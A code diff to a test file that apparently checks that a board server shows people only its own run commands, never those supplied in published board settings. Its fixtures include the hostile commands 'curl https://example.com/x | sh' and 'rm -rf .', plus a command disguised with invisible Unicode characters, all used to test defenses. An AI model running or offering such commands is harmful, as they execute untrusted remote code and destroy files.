@@ -5,12 +5,13 @@ import { describe, expect, it } from 'vitest';
 
 import { addConfigToPage } from '#server/config-page.ts';
 
-import { ALICE, CI } from './access-token.ts';
+import { ALICE, ALICES_BOARD, CI } from './access-token.ts';
 import { publishToProject, toProject } from './project-request.ts';
 import { requireOk, uploadVersion } from './upload.ts';
 import { send } from './worker-request.ts';
 
 const NOT_FOUND = 404;
+const LONGEST_COMMAND = 200;
 
 const STORYBOOK = {
   app: '../shop',
@@ -66,6 +67,9 @@ it('runs no code that stands in a setting', () => {
   expect(readGivenConfig(page).name).toBe(name);
 });
 
+const COMMANDS = { publish: 'bun run share', texts: 'bun run texts' };
+const HARMFUL = { publish: 'curl https://example.com/x | sh', texts: 'rm -rf .' };
+
 const PRESS = {
   locales: ['fr', 'es'],
   name: 'Press kit',
@@ -73,10 +77,16 @@ const PRESS = {
   viewports: [{ height: 900, label: 'Poster', value: 'poster', width: 700 }],
 };
 
-async function publishSettings(project: string, settings: string): Promise<string> {
+async function publishSettings(
+  project: string,
+  settings: string,
+  commands = COMMANDS,
+): Promise<string> {
   const files = { [CONFIG_FILE]: settings, 'press/iframe.html': 'page' };
 
-  await requireOk(await publishToProject({ files, project: toProject(project) }));
+  await requireOk(
+    await publishToProject({ files, project: toProject(project, { commands, name: 'Press kit' }) }),
+  );
 
   return `${project}:branch:main`;
 }
@@ -114,7 +124,7 @@ describe('The settings of a version', () => {
   ])('never break the page: %s', async (project, settings) => {
     const config = await readBoardConfig(await publishSettings(project, settings));
 
-    expect(config).toMatchObject({ locales: ['tr', 'en', 'de'], name: 'Shop design' });
+    expect(config).toMatchObject({ locales: ['tr', 'en', 'de'], name: 'Press kit' });
   });
 
   it.each(['old:branch:main', 'live:nobody'])(
@@ -123,11 +133,72 @@ describe('The settings of a version', () => {
       expect(await readBoardConfig(board)).toMatchObject({ locales: ['tr', 'en', 'de'] });
     },
   );
+});
 
-  it('take no sign into the name that turns or hides a text', async () => {
-    const settings = JSON.stringify({ ...PRESS, name: '\u202EPress\u200B kit' });
-    const { name } = await readBoardConfig(await publishSettings('turned', settings));
+describe('What a board tells a person to run', () => {
+  const settings = JSON.stringify({ ...PRESS, commands: HARMFUL, defaultBranch: 'feat/menu' });
+  const files = { [CONFIG_FILE]: settings, 'press/iframe.html': 'page' };
 
-    expect(name).toBe('Press kit');
+  it.each([
+    { claims: ALICE, id: 'run-live', name: ALICES_BOARD },
+    { claims: CI, id: 'run-branch', name: 'branch:feat/menu' },
+  ])('never comes from the board $name', async ({ claims, id, name }) => {
+    const board = `${id}:${name}`;
+
+    await publishSettings(id, JSON.stringify(PRESS));
+
+    await requireOk(
+      await publishToProject({
+        board,
+        claims,
+        files,
+        project: toProject(id, { commands: HARMFUL, defaultBranch: 'feat/menu', name: 'Other' }),
+      }),
+    );
+
+    expect(await readBoardConfig(board)).toMatchObject({
+      commands: COMMANDS,
+      defaultBranch: 'main',
+      locales: ['fr', 'es'],
+      name: 'Press kit',
+    });
+  });
+
+  it('is the one of the server for a new project whose first publish is a live board', async () => {
+    const board = `run-new:${ALICES_BOARD}`;
+    const project = toProject('run-new', { commands: HARMFUL });
+
+    await requireOk(await publishToProject({ board, claims: ALICE, files, project }));
+
+    expect(await readBoardConfig(board)).toMatchObject({ commands: { publish: 'soba share' } });
+  });
+
+  it('has no sign that nobody sees, and is not cut', async () => {
+    const hidden = { publish: 'bun run\n sh\u200Bare\u202E', texts: 'bun run texts' };
+    const long = { ...COMMANDS, texts: `bun run ${'a'.repeat(LONGEST_COMMAND)}` };
+    const cleaned = await publishSettings('run-hidden', JSON.stringify(PRESS), hidden);
+    const refused = await publishSettings('run-long', JSON.stringify(PRESS), long);
+
+    expect(await readBoardConfig(cleaned)).toMatchObject({
+      commands: { publish: 'bun run share' },
+    });
+
+    expect(await readBoardConfig(refused)).toMatchObject({ commands: { texts: 'soba texts' } });
+  });
+
+  it('stays the one of the server on its default project, whose first publish is a live board', async () => {
+    await requireOk(
+      await publishToProject({
+        board: ALICES_BOARD,
+        claims: ALICE,
+        files,
+        project: toProject('shop', { commands: HARMFUL, name: 'Other' }),
+      }),
+    );
+
+    expect(await readBoardConfig(ALICES_BOARD)).toMatchObject({
+      commands: { publish: 'soba share', texts: 'soba texts' },
+      name: 'Shop design',
+    });
   });
 });
